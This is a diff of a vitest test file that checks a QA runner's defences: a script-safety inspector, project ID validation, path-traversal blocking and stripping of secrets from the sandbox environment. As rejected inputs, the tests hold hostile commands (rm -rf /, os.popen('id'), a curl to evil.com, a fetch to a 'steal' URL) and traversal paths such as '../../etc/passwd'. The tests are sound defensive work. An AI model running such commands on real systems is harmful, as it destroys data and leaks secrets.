@@ -2,7 +2,13 @@ import { describe, it, expect, beforeEach, afterEach } from "vitest";
 import fs from "fs";
 import path from "path";
 import os from "os";
-import { loadDotenv, validateTestScriptSafety } from "../index";
+import {
+  loadDotenv,
+  validateTestScriptSafety,
+  isValidProjectId,
+  resolveSafePath,
+  buildSafeSandboxEnv
+} from "../index";
 
 describe("loadDotenv parser", () => {
   let tmpDir: string;
@@ -50,7 +56,45 @@ describe("validateTestScriptSafety security inspector", () => {
   it("should reject dangerous subprocess or external network calls", () => {
     expect(validateTestScriptSafety("require('child_process').exec('ls')").safe).toBe(false);
     expect(validateTestScriptSafety("import os\nos.system('rm -rf /')").safe).toBe(false);
+    expect(validateTestScriptSafety("import os\nos.popen('id')").safe).toBe(false);
+    expect(validateTestScriptSafety("import shutil\nshutil.rmtree('/tmp/a')").safe).toBe(false);
     expect(validateTestScriptSafety("import subprocess\nsubprocess.Popen(['curl', 'http://evil.com'])").safe).toBe(false);
     expect(validateTestScriptSafety("fetch('https://malicious-domain.com/steal')").safe).toBe(false);
+  });
+});
+
+describe("QA Runner path and sandbox env security", () => {
+  it("validates project IDs strictly", () => {
+    expect(isValidProjectId("proj-123_abc")).toBe(true);
+    expect(isValidProjectId("../escape")).toBe(false);
+    expect(isValidProjectId("proj/nested")).toBe(false);
+    expect(isValidProjectId("")).toBe(false);
+  });
+
+  it("blocks path traversal and sibling prefix bypasses in resolveSafePath", () => {
+    const base = path.resolve("/tmp/valkyrie-sandbox/proj-1");
+    expect(resolveSafePath(base, "tests/test_app.py")).toBe(path.join(base, "tests", "test_app.py"));
+    expect(resolveSafePath(base, "../proj-10/evil.py")).toBeNull();
+    expect(resolveSafePath(base, "../../etc/passwd")).toBeNull();
+    expect(resolveSafePath(base, "file\0.py")).toBeNull();
+  });
+
+  it("strips sensitive credentials from sandbox environment", () => {
+    process.env.GEMINI_API_KEY = "test-gemini";
+    process.env.ORCHESTRATOR_INTERNAL_SECRET = "test-internal";
+    process.env.JWT_SECRET = "test-jwt";
+    process.env.COHERE_API_KEY = "test-cohere";
+
+    const safeEnv = buildSafeSandboxEnv("/tmp/sandbox-test");
+    expect(safeEnv.GEMINI_API_KEY).toBeUndefined();
+    expect(safeEnv.ORCHESTRATOR_INTERNAL_SECRET).toBeUndefined();
+    expect(safeEnv.JWT_SECRET).toBeUndefined();
+    expect(safeEnv.COHERE_API_KEY).toBeUndefined();
+    expect(safeEnv.PYTHONPATH).toBe("/tmp/sandbox-test");
+
+    delete process.env.GEMINI_API_KEY;
+    delete process.env.ORCHESTRATOR_INTERNAL_SECRET;
+    delete process.env.JWT_SECRET;
+    delete process.env.COHERE_API_KEY;
   });
 });
